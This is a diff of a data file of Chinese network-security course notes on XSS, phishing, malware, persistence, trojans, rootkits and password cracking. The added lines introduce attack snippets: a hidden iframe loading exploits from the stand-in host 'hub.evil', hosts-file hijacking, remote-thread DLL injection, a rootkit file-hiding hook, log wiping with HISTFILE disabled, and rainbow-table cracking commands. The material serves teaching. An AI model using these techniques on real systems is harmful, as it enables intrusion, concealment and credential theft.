-        '防御 XSS 须双端联防：**服务端**坚持“限制、拒绝、净化”——对输入严格校验白名单，更关键的是在将数据输出渲染至 HTML 时执行**输出净化编码（如 `HTMLEncode()`）**，将 `<`、`>`、`&`、`"`、`\'` 转为安全实体字符，使浏览器仅作纯文本展示而不当作脚本解析；**客户端与会话层**则应为敏感会话 Cookie 设置 **`HttpOnly`** 标志（禁止 JavaScript 通过 `document.cookie` 读取，即使发生 XSS 也能保住会话凭证），并提高浏览器安全等级、规范上网习惯。',
+        '2. 前后端防御代码：`HTMLEncode()` + `HttpOnly` + CSP 响应头',
+        '```js\n// ✅ 服务端/前端输出 HTML 实体编码函数（HTMLEncode）\nfunction htmlEncode(str) {\n  return String(str)\n    .replace(/&/g, "&amp;")\n    .replace(/</g, "&lt;")\n    .replace(/>/g, "&gt;")\n    .replace(/"/g, "&quot;")\n    .replace(/\'/g, "&#x27;");\n}\n```\n```http\n# ✅ 会话 Cookie 启用 HttpOnly（阻断 JS 读 document.cookie）与 SameSite\nSet-Cookie: sid=9f8a7b6c5d; HttpOnly; Secure; SameSite=Lax; Path=/\n\n# ✅ 部署 CSP（内容安全策略）禁止内联脚本与未授权外域脚本加载\nContent-Security-Policy: default-src \'self\'; script-src \'self\'; object-src \'none\';\n```',
       ],
     ],
     example:
-      '【防御深挖】`HttpOnly` 能否彻底阻止 XSS 蠕虫？答：**不能完全阻止**。`HttpOnly` 虽可防止 JS 读取 `document.cookie` 盗取令牌，但 XSS 蠕虫借同源 AJAX 发起 POST 请求时浏览器会自动附带 Cookie，因此根本解决之道仍在服务端严格的输入过滤与输出编码（`HTMLEncode()`）。',
+      '【防御深挖】`HttpOnly` 能否彻底阻止上述 AJAX XSS 蠕虫？答：**不能**。`HttpOnly` 阻止的是脚本读取 `document.cookie`，但同源 `XMLHttpRequest` 发 POST 时浏览器仍会自动附加 Cookie！根治仍须依赖服务端输出编码 `HTMLEncode()` 与 CSP 策略。',
   },
   kp29: {
     sections: [
       [
-        '1. Web 钓鱼的域名伪装艺术与 IDN 同形异义攻击',
-        '网络钓鱼（Phishing）通常通过“架设高仿假网站 + 垃圾邮件/DNS 中毒/Pharming 引流”窃取账号口令与金融信息。攻击者善用五类视觉与技术欺骗手段：① 直接使用数字 IP 代替域名掩盖真实归属；② 注册极易看错的**形似域名**（如用数字 `1` 冒充字母 `l`：`www.1enovo.com` vs `www.lenovo.com`，或 `shoufan.com` vs `shoufang.com.cn`）；③ **IDN 同形异义 URL（RFC 3492 Punycode）**——利用国际化域名支持多国字符集的特性，选用视觉与拉丁字母完全一致的西里尔/希腊字符拼装假域名，肉眼极难分辨；④ URL 编码混淆与超长子域名障眼法；⑤ 篡改受害者本地 `hosts` 文件强制劫持正规域名解析。防范钓鱼需牢记认证强度梯队：**硬件 U 盾 > 软件证书 > 纯口令**，并坚持核对地址栏域名、关键网站直接手动访问及启用浏览器反钓鱼警告。',
+        '1. IDN 同形异义 URL（Punycode）与本地 `hosts` 劫持示例',
+        'Web 钓鱼常用五类欺骗手段：IP 代替域名、形似域名（`1enovo.com` vs `lenovo.com`、`shoufan.com` vs `shoufang.com.cn`）、**IDN 同形异义攻击（RFC 3492 Punycode）**、URL 编码混淆与篡改 `hosts` 文件：\n```text\n# IDN 同形异义攻击：西里尔字母 "а"(U+0430) 与拉丁字母 "a"(U+0061) 肉眼几乎无法分辨\n视觉显示：https://www.pаypal.com/\n真实解码：https://www.xn--pypal-4ve.com/\n\n# 篡改本地 hosts 文件劫持正规域名解析（%SystemRoot%\\System32\\drivers\\etc\\hosts）\n203.0.113.88   onlinebank.example.com   # 强制导流至高仿钓鱼站\n```',
       ],
       [
-        '2. 网页木马（Drive-by Download）感染链与浏览器沙箱防护',
-        '网页木马（简称“网马”）利用浏览器内核或第三方插件（ActiveX/Flash/PDF 等）的内存破坏漏洞（如历史上横行的 MS06-014 与 MS07-017 ANI 光标漏洞），通过被攻陷网站植入的多层隐藏 `<iframe>` / `<script>` 跳转链，在用户仅仅浏览网页而无需任何下载确认的情况下静默释放并执行木马程序。有效防御网页木马的核心在于：① 及时开启操作系统、浏览器及插件自动安全更新；② 选用具备多进程沙箱隔离机制的现代浏览器；③ 开启防病毒软件网页实时监控，警惕可疑未知链接。',
+        '2. 网页木马（Drive-by Download）多层跳转链与沙箱防护',
+        '网马利用浏览器/插件漏洞（如 MS06-014、MS07-017 ANI 动画光标漏洞），通过被攻陷网站植入多层隐藏 `<iframe>` 静默感染：\n```html\n<!-- 第 1 层：被入侵正常门户页面被植入隐藏跳转 -->\n<iframe src="http://hub.evil/gate.html" width="0" height="0" frameborder="0"></iframe>\n<!-- 第 2 层：gate.html 探测浏览器版本并下发对应 0day/1day Exploit 释放木马 -->\n```\n防范要点：身份认证牢记强度梯队 **硬件 U 盾 > 软件证书 > 纯口令**；日常启用系统/浏览器自动更新、选用多进程沙箱浏览器并开启杀软网页实时监控。',
       ],
     ],
     example:
-      '【防护排序题】某网银系统提供静态口令、数字软证书和硬件 U 盾三种身份验证方式，抵御钓鱼窃密与木马窃取的安全性由高到低依次为：**硬件 U 盾 > 软证书 > 口令**（因硬件 U 盾私钥永不出芯片，且需物理按键确认交易）。',
+      '【防护排序】抵御钓鱼网站与木马窃密的身份认证强度从高到低依次为：**硬件 U 盾 > 软证书 > 纯静态口令**（硬件 U 盾私钥永不出安全芯片且须物理按键确认）。',
   },
   kp30: {
     sections: [
       [
-        '1. 病毒、蠕虫、木马三大主力横向辨析',
-        '早期恶意代码泛称计算机病毒，现代严格区分为多种形态：**计算机病毒（Virus）**必须寄生于可执行文件或引导区，运行后通过**前附着、插入、覆盖、后附着**四种方式复制并感染其他宿主文件（经典如改写 MBR/BIOS 的 **CIH**、Word 宏病毒 **Melissa**、感染 PE 文件的**熊猫烧香**）。**计算机蠕虫（Worm）**是独立运行的恶意程序，无需宿主文件，能主动扫描网络漏洞、利用邮件通讯录或 P2P 自动向其他主机传播自身副本（如攻陷 IIS 的 **Code Red**、利用 SQL Server 溢出的 **SQL Slammer**、VBS 情书蠕虫 **ILOVEYOU**）。**特洛伊木马（Trojan）**一般**不具备主动自我繁殖能力**，而是伪装成有用程序诱骗运行，暗中开放后门实现远程控制或窃密（如冰河、SubSeven、灰鸽子）。',
+        '1. 五大恶意代码横评与经典案例细节',
+        '- **病毒（Virus）**：寄生宿主文件，通过**前附着、插入、覆盖、后附着**感染其他文件。案例：**CIH**（1998，写 MBR/改 BIOS）、**Melissa**（1999，Word 宏邮件）、**熊猫烧香**（2007，感染 PE）。\n- **蠕虫（Worm）**：无需宿主，独立主动扩散副本（邮件/P2P/IRC/网络漏洞）。案例：**ILOVEYOU**（2000，`.TXT.vbs` 全球损百亿美元）、**Code Red**（2001，攻 IIS 40 万台）、**SQL Slammer**（2003，10 分钟感 7.5 万台，覆写返回地址为 `sqlsort.dll` 的 **`0x42B0C9DC` `jmp esp`** → `EB 0E` 短跳 → `0x90` 滑行区）。\n- **木马（Trojan）**：一般不主动繁殖，伪装诱骗后开放后门远控/窃密（冰河、SubSeven、灰鸽子）。\n- **间谍软件（Spyware）**：分明确有害的恶意间谍软件（`LPT$VPN.xxx` 默认查杀）与合法厂商灰色软件（`TMAPTN.PTN` 默认关闭）。\n- **逻辑炸弹与 Rootkit/Bootkit**：条件触发破坏；深度隐藏驻留。',
       ],
       [
-        '2. 间谍软件、灰色软件、逻辑炸弹与 Rootkit',
-        '**间谍软件（Spyware）**未经许可窃取键盘输入、日志、Cookie、截屏并外传，按来源与法律边界细分为“恶意间谍软件”（黑客制作，杀软默认开启查杀）与“灰色软件”（部分合法开发商推出的广告/捆绑/监控工具，存在法务争议，杀软常默认关闭需用户手动启用）。**逻辑炸弹**潜伏于系统中等待特定日期或业务条件触发破坏；**Rootkit/Bootkit** 则专注于夺取高权限并深度隐藏自身及其他恶意代码痕迹。流行趋势呈现区域定向化、逼近零日攻击（Zero-Day）以及病毒/蠕虫/木马/间谍软件融合化。',
+        '2. 恶意代码流行趋势（2021 CNCERT 数据印证）',
+        '2021 上半年 CNCERT 捕获恶意样本约 2,307 万个、我国境内感染主机 446 万台。总体呈现三大趋势：① **范围**从全球爆发转向地域/行业定向；② **速度**逼近零日攻击（Zero-Day）；③ **方式**病毒、蠕虫、木马、间谍软件高度融合联动作战。',
       ],
     ],
     example:
-      '【高频判断】特洛伊木马与计算机蠕虫的本质区别在于：蠕虫无需宿主即可通过网络漏洞自动复制传播自身副本，而特洛伊木马通常不自我繁殖，主要依靠伪装欺骗或漏洞植入潜伏窃密与远控。',
+      '【高频判断】特洛伊木马与计算机蠕虫的核心区别在于：蠕虫无需宿主即可通过网络漏洞自动复制传播自身副本，而木马一般不自我繁殖，侧重伪装潜伏与远程控制。',
   },
   kp31: {
     sections: [
       [
-        '1. 强传播途径 vs 非传播进入途径',
-        '恶意代码进入目标系统的渠道可划分为两大类：**五大强传播途径**（常见于病毒与蠕虫）：① **电子邮件**（HTML 内嵌脚本或社工伪装附件，借通讯录爆发）；② **网络共享**（扫描局域网 `ADMIN$`、`IPC$`、`C$`、`D$` 等默认共享，借空口令或自带字典爆破后投放伪装成游戏/注册机的副本）；③ **P2P/网盘共享**（放入共享目录诱骗下载）；④ **系统及软件漏洞**（如 RPC-DCOM MS03-026、WebDAV MS03-007、LSASS MS04-011 振荡波）；⑤ **移动磁盘（U 盘）传播**。**四大弱传播/非传播进入途径**（多见于木马与间谍软件）：网页挂马感染、与正常软件捆绑、用户直接误运行、由其他恶意程序下载器（Downloader）释放。',
+        '1. 恶意代码三步感染模型与强/弱传播途径',
+        '感染三步：① 经特定途径进入系统 → ② 修改配置实现开机自启动 → ③ 激活载荷功能（注意：**除引导区病毒外，其他恶意代码均须获得执行机会**）。\n- **五大强传播途径**：电子邮件（HTML 脚本/附件借通讯录）、网络共享（扫描 `ADMIN$`/`IPC$`/`C$`/`D$`/`E$` 默认共享+弱口令）、P2P/网盘共享、系统与软件漏洞（MS03-026 RPC-DCOM、MS03-007 WebDAV、MS04-011 LSASS 振荡波）、移动磁盘。\n- **四大非传播进入途径**（木马/间谍软件主力）：网页挂马、与正常软件捆绑、用户直接误运行、由下载器（Downloader）释放。',
       ],
       [
-        '2. 聚焦幕后本质：恶意代码五大隐性行为',
-        '相较于弹窗、卡顿等显性症状，安全分析更应紧盯恶意代码的**五大隐性行为**：① **下载与后门（Downloader & Backdoor）**——自动连网下载新变种或开放端口/连接 IRC 频道待命；② **信息收集（Stealer）**——窃取即时通讯、网游、网银账密并经自带 SMTP 引擎静默外发；③ **文件感染（Infector）**——向正常 PE 程序注入病毒体；④ **网络攻击（Attacker）**——以失陷主机为跳板扫描内网漏洞或发动局域网 ARP 欺骗瘫痪网段；⑤ **自身隐藏（Hide & Rootkit）**——设置隐藏/系统/只读属性、修改注册表隐藏选项，甚至加载 `.SYS` 内核驱动隐身。',
+        '2. 穿透表象直击五大隐性行为',
+        '① **下载与后门（Downloader & Backdoor）**；② **信息收集（Stealer，SMTP 外发网银/游戏账密）**；③ **文件感染（Infector，如 $$\\texttt{PE\\_LOOKED}$$/熊猫烧香）**；④ **网络攻击（Attacker，如振荡波扫漏洞或局域网 ARP 欺骗木马瘫痪网段）**；⑤ **自身隐藏（Hide & Rootkit，设隐藏/系统/只读属性并加载 `.SYS` 驱动）**。',
       ],
     ],
     example:
-      '【安全运维启示】内网中一旦有一台未打补丁且存在弱口令的主机感染网络共享蠕虫或 ARP 欺骗木马，会迅速波及同网段主机，因此关闭 `ADMIN$`/`IPC$` 默认共享与及时修补系统漏洞至关重要。',
+      '【运维启示】内网一台未打补丁且存弱口令的主机感染共享蠕虫或 ARP 欺骗木马会瞬间殃及同网段主机，因此关闭 `ADMIN$`/`IPC$` 默认共享与定期打补丁极为关键。',
   },
   kp32: {
     sections: [
       [
-        '1. 五大持久化自启动入口详解',
-        '除直接寄生磁盘主引导记录的引导区病毒外，绝大多数恶意代码都必须修改系统启动配置以抵抗重启：① **注册表（最常见）**——包括 `HKLM` 与 `HKCU` 下 `...\\CurrentVersion` 的 `Run`、`RunOnce`、`RunServices`、`RunServicesOnce` 键值；**文件关联劫持**（将 `HKCR\\exefile\\shell\\open\\command` 键值从 `"%1" %*` 篡改为 `virus.exe %1 %*`，导致用户每打开一个 exe 就激活一次病毒）；注册为系统服务；以及利用浏览器辅助对象 **BHO** 随浏览器启动。② **系统初始化配置文件**——`wininit.ini` 的 `[Rename]` 节、`win.ini` 的 `[windows]` 节（`load=`/`run=`）与 `system.ini` 的 `[boot]` 节（`Shell = Explorer.exe virus.exe`）。③ **批处理文件**——`%windows%\\winstart.bat` 及 DOS 时代 `autoexec.bat`。④ **启动文件夹**——用户 `StartUp` 与公共 `Common StartUp` 目录。',
+        '1. Windows 注册表/配置文件/启动目录完整自启动路径清单',
+        '```text\n# ① 注册表自启动项（最常见）\nHKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\{Run, RunOnce, RunServices, RunOnceEx}\nHKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\{Run, RunOnce, RunServices}\n\n# ② 文件关联劫持（双击任意 .exe / .txt 均先启动木马）\nHKCR\\exefile\\shell\\open\\command   原值: "%1" %*            恶意: virus.exe %1 %*\nHKCR\\txtfile\\shell\\open\\command   原值: notepad.exe %1     恶意: Sysexplr.exe %1\n\n# ③ 系统服务、Winlogon、AppInit_DLLs、BHO 与屏幕保护程序\nHKLM\\SYSTEM\\CurrentControlSet\\Services\\<ServiceName>\nHKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\<Key> (DllName)\nHKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows\\AppInit_DLLs\nHKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Browser Helper Objects\nHKCU\\Control Panel\\desktop  ->  SCRNSAVE.EXE (闲置触发 .scr PE 木马)\n\n# ④ 早期系统配置文件、批处理与启动文件夹\n%windows%\\wininit.ini ([Rename]) | win.ini (load=/run=) | system.ini (Shell=Explorer.exe virus.exe)\n%windows%\\winstart.bat | autoexec.bat | StartUp / Common StartUp 目录\n```',
       ],
       [
-        '2. 恶意代码三大系统加载形态',
-        '从运行时寄宿形态观察，恶意代码自启动后呈现三种层级形态：① **独立服务与进程（`.EXE`）**——最直观但也最易在任务管理器暴露；② **嵌入正常系统进程（`.DLL` / `.OCX`）**——以动态链接库或控件形态注入 `explorer.exe`/`svchost.exe` 等合法白进程内存空间，隐蔽度大幅提高；③ **内核驱动程序（`.SYS`）**——加载至 Ring 0 内核态，拥有最高权限并常用于部署 Rootkit 隐藏机制。',
+        '2. 路径优先级劫持与三大加载形态',
+        '早期 Windows 启动搜寻顺序为 `%SystemDrive%`（`C:\\`）→ `%SystemRoot%\\System32` → `%SystemRoot%`，Code Red 曾据此在 `C:\\` 与 `D:\\` 放置仿冒 `EXPLORER.EXE`；现代演变为 **DLL 搜索顺序劫持（白加黑）**。三大加载形态：独立进程/服务（`.EXE`）、注入白进程动态库（`.DLL`/`.OCX`）、内核驱动（`.SYS`）。',
       ],
     ],
     example:
-      '【应急排查技巧】若发现每次双击任何 `.exe` 程序都会弹出异常窗口或重新唤醒已删除木马，应立即重点核查注册表 `HKCR\\exefile\\shell\\open\\command` 是否遭遇了文件关联劫持！',
+      '【应急排查技巧】若发现每次双击任何 `.exe` 程序都会弹出异常窗口或死灰复燃，应第一时间核查注册表 `HKCR\\exefile\\shell\\open\\command` 是否被修改！',
   },
   kp33: {
     sections: [
       [
-        '1. 木马植入伪装与保活机制',
-        '特洛伊木马（Trojan）以**隐蔽性强、潜伏/保活能力强、非授权性**著称，通常采用 **C/S 架构**（攻击者操作控制端，受害机潜伏服务端）。为欺骗用户运行并逃避人工巡检，木马演化出多种植入与伪装手法：冒充图片/视频/游戏图标、借捆绑器与正常安装包合体、**“白加黑”劫持**（把恶意黑 DLL 与带正规数字签名的合法白程序放在同一目录借其加载）、将自身存入 `system32` 并起高仿系统名（如用 `Svch0st.exe` 鱼目混珠冒充 `Svchost.exe`），以及采用**双进程互相监控拉起**实现顽固保活（如经典国产木马“冰河”）。',
+        '1. Mini 木马 TCP Socket 服务端 C 伪代码与冰河双进程保活',
+        '课件第六章（p79）以 Mini 木马剖析传统正向监听服务端的核心 Socket 流程：\n```c\n/* 早期正向监听木马服务端核心框架（被控端监听等待控制端连入） */\nint srv = socket(AF_INET, SOCK_STREAM, 0);\nbind(srv, (struct sockaddr *)&addr, sizeof(addr));  /* 绑定本地隐蔽端口 */\nlisten(srv, 5);                                      /* 进入被动监听 */\nwhile (1) {\n    int cli = accept(srv, NULL, NULL);               /* 等待控制端连接（易被 NAT/防火墙拦） */\n    handle_remote_command(cli);                      /* 执行命令/读写文件/窃密 */\n    closesocket(cli);\n}\n```\n**冰河（Glacier）双进程互保**：`Kernel32.exe` 走 `Run`/`RunServices` 开机启动，`Sysexplr.exe` 劫持 `.txt` 打开方式；打开文本文件时 `Sysexplr.exe` 自动检查 `Kernel32.exe`，若被删则重新生成并恢复启动项。常见仿冒路径：`Svch0st.exe`、`Spo0lsv.exe`、`Kernel16.DLL`、NetBull（端口 `23444`，`checkdll.exe`）。',
       ],
       [
-        '2. 五大通信连接演进与针对性防御',
-        '传统木马在受害机监听固定 TCP/UDP 端口等待攻击者连入，极易被防火墙与 NAT 网关阻断。现代木马发展出更隐蔽的通信建链技术：① **反弹端口型木马**——颠倒连接方向，由受害机服务端主动向外发起连接至攻击者公网控制端，因防火墙通常放行内网出站 80/443 流量，可轻松穿透 NAT 与防火墙；② **合并端口木马**——挂钩复用已有合法 Web/FTP 服务端口，不新增监听端口；③ **ICMP 协议通信**——彻底抛弃端口，将控制指令与窃密数据封装在 ICMP Echo 报文数据区传输；④ **原始套接字嗅探型**——平时不开端口仅监听特定触发报文。防御木马须采取“查自启与 `system32` 仿冒文件 + 查异常外连/反弹端口 + 配置严格出站防火墙 + 内存检测注入线程/DLL + 规范软件下载来源”的组合拳。',
+        '2. 反弹端口（全/半反弹）、合并端口、ICMP 与原始套接字木马',
+        '为突破 NAT 与入站防火墙，木马将“监听/连接”角色反转：① **全反弹端口**：被控端主动连接控制端 TCP 80/443（缺陷：暴露控制端固定 IP）；② **半反弹端口**：控制端先向第三方肉鸡下指令，被控端连肉鸡取指令后再直连控制端（降低前期暴露）；③ **合并端口**：替换系统 DLL 复用 80/443 等合法服务端口；④ **ICMP 通信**：伪装 Ping 进程将命令藏入 ICMP 数据区，不占任何端口；⑤ **原始套接字嗅探型**：平素无端口，仅在网卡嗅探到约定暗号包后激活回连。',
       ],
     ],
     example:
-      '【攻防思考】为什么只配置“阻断所有外部主动入站连接”的防火墙规则依然挡不住新型木马回连？答：因为**反弹端口型木马**是由内网受害主机主动发起出站连接（常伪装访问外部 80/443 端口），必须配合出站流量管控与行为审计才能有效拦截！',
+      '【攻防思考】只配置“阻断一切外部主动入站连接”的防火墙为何挡不住反弹木马？答：因为反弹木马是由内网受害机**主动向外部 TCP 80/443 发起出站连接**，必须结合出站流量审计与进程白名单防御！',
   },
   kp34: {
     sections: [
       [
-        '1. 三层 Rootkit 与 Hook 钩子核心原理',
-        'Rootkit 专司深度隐藏与持久后门，按驻留特权级分为三层：① **应用级**——直接替换 `ps`、`ls`、`netstat`、`login` 等系统工具屏蔽恶意条目；② **内核级**——侵入操作系统内核，Linux 分为借助内核模块接口加载的 **LKM Rootkit** 与直接改写 `/dev/mem`、`/dev/kmem` 内存的 **非 LKM Rootkit**；③ **硬件级（BIOS Rootkit / Bootkit）**——先于 OS 加载夺取控制权，甚至通过虚拟化技术接管整个系统。其核心技术 **Hook（钩子）**本质是函数调用链上的“**中间人**”，分为三大分支：改写内存函数入口跳转的 **Inline-Hook**；篡改各类跳转表的 **表修改型 Hook**（导入表/导出表、虚表、Windows 系统调用表 **SSDT Hook**、以及借 `sidt` 指令定位并篡改的 **IDT 中断向量表 Hook**）；以及基于异常处理/调试寄存器 `DR` 的钩子技术。',
+        '1. Windows 远程线程注入与 Linux Rootkit Hook `sys_getdents64` 伪代码',
+        '```c\n/* ① Windows 远程线程注入核心四步（把恶意 DLL 注入合法白进程隐藏运行） */\nHANDLE hProc = OpenProcess(PROCESS_ALL_ACCESS, FALSE, target_pid);\nLPVOID pMem  = VirtualAllocEx(hProc, NULL, len, MEM_COMMIT, PAGE_READWRITE);\nWriteProcessMemory(hProc, pMem, "C:\\\\evil.dll", len, NULL);\nCreateRemoteThread(hProc, NULL, 0, (LPTHREAD_START_ROUTINE)LoadLibraryA, pMem, 0, NULL);\n\n/* ② Linux LKM Rootkit Hook sys_getdents64 隐藏指定前缀文件伪代码 */\nasmlinkage long hooked_getdents64(unsigned int fd, struct linux_dirent64 *dirp, unsigned int count) {\n    long ret = orig_getdents64(fd, dirp, count); /* 先调用原系统调用拿到完整目录项 */\n    /* 遍历内核返回的 dirent64 链表：若 d_name 以 "hide_" 开头则跳过并前移覆盖，缩减 ret */\n    return filter_hidden_entries(dirp, ret, "hide_");\n}\n```',
       ],
       [
-        '2. 典型隐藏目标与恶意代码全流程处理',
-        '在 Linux 内核级 Rootkit 中，不同隐藏目标精准对应各自系统接口：隐藏文件 Hook $$\\texttt{sys\\_getdents64}$$；隐藏进程过滤 `/proc` 目录；隐藏网络连接 Hook $$\\texttt{sys\\_read}$$ 或修改 $$\\texttt{tcp4\\_seq\\_show}$$；隐藏内核模块则可 Hook 查询调用或直接将自身从**内核模块链表摘除**。Windows 端木马亦常用远程线程注入与挂接 PSAPI 实现进程隐藏。面对高度隐蔽的恶意代码，处置体系强调多维协同：样本采集依托**蜜罐捕获**，检测融合**特征码匹配 + 启发式规则 + API 劫持/沙箱行为监测**，分析坚持**静态反汇编与动态调试结合**，日常运维则落实补丁更新、关闭默认共享与主防/防火墙联动。',
+        '2. Rootkit 三层分类、Hook 链辨析与痕迹擦除',
+        '三层：应用级（替 `ps`/`ls`/`netstat`/`login`）、内核级（Linux LKM / 非 LKM 读写 `/dev/mem`、`/dev/kmem`）、硬件级（BIOS Bootkit）。\nHook 分类：Inline-Hook（直接修改函数入口指令跳转）、表修改型（导入/导出/虚表、Windows SSDT Hook、IDT Hook `sidt` 修改表项入口地址）、异常处理/调试寄存器 `DR` 断点。\n常用隐藏与反取证：`/proc` 隐进程、`sys_read`/`tcp4_seq_show` 隐连接、`sys_query_module`/`list_del` 摘链隐模块、`sys_ioctl`（`SIOCGIFFLAGS`）隐网卡混杂模式；擦除 `/var/log/{messages,lastlog,wtmp}`、`/var/run/utmp` 并设 `export HISTFILE=/dev/null`。',
       ],
     ],
     example:
-      '【概念纠偏】课件专门指出：通过 `sidt` 指令获取中断描述符表地址并直接修改表项入口函数地址属于“基于表的 IDT Hook”；而顺着表项找到原中断处理函数后修改其内部机器指令跳转则属于“基于代码的 Inline-Hook”！',
+      '【概念纠偏】通过 `sidt` 定位中断描述符表后，**改写表项中的处理函数地址**属于“表修改型 IDT Hook”；而**顺着表项修改原中断处理函数体内部机器指令跳转**则属于“Inline-Hook”！',
   },
   kp35: {
     sections: [
       [
-        '1. 身份认证与 4W 多维验证模型',
-        '身份认证（Identification and Authentication）的目标是精准鉴别请求者真实身份，仅向合法授权用户开放资源。课件将其归纳为清晰的 **4W 思路**：① **What do you know（所知）**——密码、PIN 码、密保；② **What do you have（所持）**——智能卡、硬件令牌、手机动态口令、身份证/学生证；③ **Who you are（所具）**——指纹、虹膜、声纹、人脸等生理特征；④ **Where you are（所在）**——基于地理位置或网络边界的认证（如限定校内 IP 访问、地域消费券）。口令是应用最广的认证机制，被誉为网络安全的“头等大事、最后底线”。',
+        '1. 身份认证 4W 模型与口令核心地位',
+        '身份认证确保仅授权合法主体访问资源，4W 体系涵盖：**What do you know**（口令）、**What do you have**（智能卡/微信/学生证/身份证）、**Who you are**（指纹/虹膜）、**Where you are**（消费券地域/校内 IP）。口令被称为网络安全的“The first thing and the last thing”（头等大事、最后底线）。',
       ],
       [
-        '2. 口令暴力穷举空间与安全设计的数学逻辑',
-        '理论上，如果不限时间与尝试次数，任何静态口令最终都会被穷举攻破。安全口令设计的技术核心在于**以指数级提高攻击者的时间代价**。设单字符可选集合大小为 $$C$$，口令长度为 $$L$$，则穷举空间为 $$N = C^L$$。以课件 7 位口令为例：纯数字（$$C = 10$$）仅有 $$10^7$$（1000 万）种组合，现代 GPU 毫秒级即可穷举完毕；若混合使用数字（10）+ 小写字母（26）+ 大写字母（26）+ 常见特殊符号（32）共 $$C = 94$$ 种字符，同样 7 位长度的空间暴增至 $$94^7 \\approx 6.48 \\times 10^{13}$$（课件取约 $$6 \\times 10^{13}$$），暴力破解代价陡增六个数量级以上。',
+        '2. 口令穷举搜索空间与时间成本估算表',
+        '设字符集大小 $$C$$、口令长度 $$L$$，搜索空间为 $$N = C^L$$：\n```text\n长度 L=7，纯数字 (C=10)              : 10^7  = 10,000,000（GPU 毫秒级穷举）\n长度 L=7，小写字母 (C=26)            : 26^7  ≈ 8.03 × 10^9\n长度 L=7，数字+大小写+32 符号 (C=94) : 94^7  ≈ 6.48 × 10^13（课件近似 6 × 10^13）\n长度 L=10，纯小写字母 (C=26)         : 26^10 ≈ 1.41 × 10^14（课件 WPA 示例参考）\n长度 L=12，94 字符集 (C=94)          : 94^12 ≈ 4.76 × 10^23（算力难以企及）\n```',
       ],
     ],
     example:
-      '【计算对比】将 8 位纯数字口令改为 8 位“大小写字母 + 数字”口令（字符集 $$C = 26+26+10 = 62$$），其搜索空间由 $$10^8$$ 跃升为 $$62^8 \\approx 2.18 \\times 10^{14}$$，提升了约 218 万倍。',
+      '【计算对比】把 8 位纯数字口令改为 8 位“大小写字母 + 数字”（$$C = 62$$），搜索空间从 $$10^8$$ 跃升为 $$62^8 \\approx 2.18 \\times 10^{14}$$，暴力代价放大 **218 万倍**！',
   },
   kp36: {
     sections: [
       [
-        '1. 主动猜解类攻击与彩虹表“空间换时间”原理',
-        '口令攻击按交互方式分为**主动攻击**与**被动截获**。主动攻击涵盖三类核心技术：① **字典攻击**——将常见弱口令、泄露库或结合目标个人信息生成的纯文本字典逐一试探，效率极高（工具：`pydictor` 可生成爆破/网站/社工定制字典，`L0phtCrack` 支持字典与审计）；② **强力（暴力）攻击与组合攻击**——遍历全部字符组合或按规律拼接字母数字，适合短口令及无尝试次数限制的离线场景（典型如 `ARCHPR` 破解加密压缩包）；③ **彩虹表攻击（Rainbow Tables）**——预先计算海量明文与对应 MD5/LM/NTLM 哈希的压缩链式映射表，破解时通过查表快速反推明文，本质是**以空间换时间**（代表工具：`Ophcrack` 界面友好提供免费表、`RainbowCrack` 命令行支持 CUDA 扩展名 `.rt`、`Free Rainbow Tables` 压缩索引支持分布式扩展名 `.rti`）。',
+        '1. 彩虹表“以空间换时间”链条原理与 Python 模拟',
+        '传统暴力破解每次计算哈希耗费极高 CPU；普通查表需要保存天文数字的 `(明文, 哈希)` 对而磁盘爆满。**彩虹表（Rainbow Tables）**巧妙地交替使用**哈希函数 `H`** 与**归约函数 `R`** 构造定长链条，磁盘**仅存储链首 `p0` 与链尾 `pk`**，破解时反向逐段试算还原：\n```python\n# 彩虹表预计算链示意：p0 --H--> h0 --R--> p1 --H--> h1 ... --R--> pk\ndef build_rainbow_chain(p_start: str, chain_len: int, H, R):\n    p = p_start\n    for _ in range(chain_len):\n        h = H(p)      # 哈希：明文 -> 摘要（如 MD5/NTLM）\n        p = R(h)      # 归约：摘要 -> 候补明文空间\n    return (p_start, p)  # 仅落盘保存 (链首, 链尾)，大幅压缩存储！\n```',
       ],
       [
-        '2. 被动截获类攻击与场景选择',
-        '当目标口令很强难以离线猜解或存在严格在线锁定策略时，攻击者转向**被动截获**：① **欺骗/钓鱼**——伪装登录页、假客户端或端口重定向诱骗用户亲手交出口令；② **网络嗅探**——在通信信道上用 `Wireshark` 捕获 HTTP/Telnet/FTP 等明文传输的用户名和密码；③ **键盘记录**——在终端植入软硬件木马记录按键序列。Windows 环境下还常配合 `NTSweep`、`NTCrack`、`PWDump` 与 `Mimikatz` 提取并审计系统凭证。',
+        '2. 主动/被动口令工具与命令实战',
+        '```bash\n# 1. pydictor 生成社工/定制纯文本口令字典\npython pydictor.py -base dL --len 6 8 -o custom.txt\n\n# 2. RainbowCrack 生成与查表破解（扩展名 .rt，支持 CUDA GPU 加速）\nrtgen md5 loweralpha 1 7 0 2400 2000000 0\nrcrack . -h 5f4dcc3b5aa765d61d8327deb882cf99\n\n# 3. 典型工具矩阵：ARCHPR（加密压缩包爆破）、Ophcrack（免费 LM/NTLM 表）、Free Rainbow Tables（.rti 分布式）\n```',
       ],
     ],
     example:
-      '【方法选型】拿到一个未加盐的 Windows LM/NTLM 哈希文件时，离线破解效率最高的手段是**彩虹表攻击**（如 Ophcrack）或高速字典攻击；若目标系统使用明文 HTTP 登录，则局域网内通过**网络嗅探**即可零爆破直接获取明文口令。',
+      '【方法选型】拿到未加盐 Windows LM/NTLM 哈希离线文件首选**彩虹表攻击**（Ophcrack/RainbowCrack）；若目标站仍用明文 HTTP 提交登录表单，局域网用 **Wireshark 网络嗅探**可零计算直接拿到明文口令。',
   },
   kp37: {
     sections: [
       [
-        '1. LM（LAN Manager）协议的四大致命缺陷',
